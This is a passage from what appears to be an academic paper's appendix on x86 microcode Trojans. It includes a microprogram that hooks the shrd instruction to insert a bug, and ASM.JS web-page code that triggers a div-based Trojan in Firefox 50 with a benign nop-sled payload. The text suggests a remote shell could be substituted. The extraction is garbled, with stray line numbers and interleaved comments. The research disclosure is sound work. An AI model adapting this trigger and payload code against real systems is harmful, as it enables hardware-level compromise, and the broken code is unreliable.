@@ -1,0 +1,361 @@
+The image was taken with an optical
+microscope with low magniﬁcation. The die is corrugated
+due to a remaining thickness below 10 micrometers. As explained in Section 7.3, we exploit the x86 shrd in-
+struction to implement both the bug attack and the timing
+attack. The bug attack in our RTL is shown in Listing 8. Note that in order to hook the shrd instruction, we have
+to set a match register to the address 0xaca. The magic
+constant as well as the bug value added to the ﬁnal com-
+putation can be arbitrarily chosen. 1
+
+2
+
+3
+
+4
+
+5
+
+6
+
+7
+
+8
+
+9
+
+10
+
+11
+
+12
+
+13
+
+14
+
+15
+
+16
+
+17
+
+18
+
+19
+
+20
+
+21
+
+22
+
+23
+
+24
+
+25
+
+26
+
+27
+
+28
+
+29
+
+30
+
+31
+
+32
+
+33
+
+34
+
+35
+
+36
+
+37
+
+38
+
+39
+
+40
+
+41
+
+// set match register 0 to 0 xaca
+
+.start 0 x0
+// load magic constant
+mov t1d , 0 x0042
+sll t1d , 16
+add t1d , 0 xf00d
+
+// compare and condense
+sub t1d , esi
+srl t2d , t1d , 16
+or t1d , t2d
+srl t2d , t1d , 8
+or t1d , t2d
+srl t2d , t1d , 4
+or t1d , t2d
+srl t2d , t1d , 2
+or t1d , t2d
+srl t2d , t1d , 1
+or t1d , t2d
+and t1d , 0 x1
+
+// invert result
+xor t1d , 0 x1
+
+// read immediate
+sub t2d , pcd , 0 x1
+ld t2d , [ t2d ]
+and t2d , 0 xff
+
+// implement semantics of shrd
+srl regmd4 , t2d
+mov t3d , 32
+sub t3d , t2d
+sll t2d , regmd6 , t3d
+or regmd4 , t2d
+
+// conditionally insert bug
+add regmd4 , t1d
+
+.sw_complete
+
+Listing 8: Microprogram that intercepts the x86
+instruction shrd and inserts a bug that can be
+leveraged for a bug attack. A.4 Using ASM.JS to remotely trigger a
+
+x86 div microcode Trojan
+
+As explained in Section 7.2, we use ASM.JS code in
+Firefox 50 to trigger the implemented x86 div Trojan. It is shown in Listing 9. Instead of using nop and int3
+instructions, arbitrary payloads can be implemented. For
+example, the attacker might deploy a remote shell as soon
+as the microcode Trojan is triggered, which establishes a
+connection to her remote control server. 1
+
+2
+
+3
+
+4
+
+5
+
+6
+
+7
+
+8
+
+9
+
+10
+
+11
+
+12
+
+13
+
+14
+
+15
+
+16
+
+17
+
+18
+
+19
+
+20
+
+21
+
+22
+
+23
+
+24
+
+25
+
+26
+
+27
+
+28
+
+29
+
+30
+
+31
+
+32
+
+33
+
+34
+
+35
+
+36
+
+37
+
+38
+
+39
+
+40
+
+41
+
+42
+
+43
+
+44
+
+45
+
+46
+
+47
+
+48
+
+49
+
+50
+
+51
+
+52
+
+53
+
+54
+
+55
+
+56
+
+57
+
+58
+
+<! DOCTYPE HTML >
+<html >
+< script >
+/*
+Firefox 50.0 32 - bit on Linux
+We use a non - weaponized payload . Instructions
+
+offset :
+=======
+0 x00000000 :
+0 x00000005 :
+
+opcodes
+=======
+05909090 a8
+05909090 cc
+
+assembly
+========
+add eax , 0 xa8909090
+add eax , 0 xcc909090
+
+become a nop - sled with a breakpoint at the
+end , if the first instruction is executed
+from offset 1:
+
+offset :
+=======
+0 x00000001 :
+0 x00000002 :
+0 x00000003 :
+0 x00000004 :
+0 x00000006 :
+0 x00000007 :
+0 x00000008 :
+0 x00000009 :
+*/
+function generate_microcode_trigger () {
+
+opcodes
+=======
+90
+90
+90
+a805
+90
+90
+90
+cc
+
+assembly
+========
+nop
+nop
+nop
+test al , 5
+nop
+nop
+nop
+int3
+
+" use asm ";
+function exec_payload ( dividend , divisor ){
+
+dividend = dividend |0;
+divisor = divisor |0;
+var val = 0;
+/* div ebx */
+val = (( dividend > > >0) /( divisor > > >0) ) > > >0;
+/* add eax , 0 xA8909090 */
+val = ( val + 0 xa8909090 ) |0;
+/* add eax , 0 xCC909090 */
+val = ( val + 0 xcc909090 ) |0;
+return val |0;
+
+}
+return exec_payload ;
+
+}
+
+function main () {
+
+/* trigger condition : */
+/* dividend */
+eax = 0 xa1a2a3a4
+/* divisor */
+ebx = 0 xb1b2b3b4
+
+trigger_microcode_trojan =
+
+generate_microcode_trigger () ;
+
+trigger_microcode_trojan ( eax , ebx ) ;
+
+}
+</ script >
+< body onload = main () >
+</ body >
+</ html >
+
+Listing 9: ASM.JS code within a remote web page
+which emits a div ebx instruction and an attacker-
+controlled payload in Firefox 50.0. 
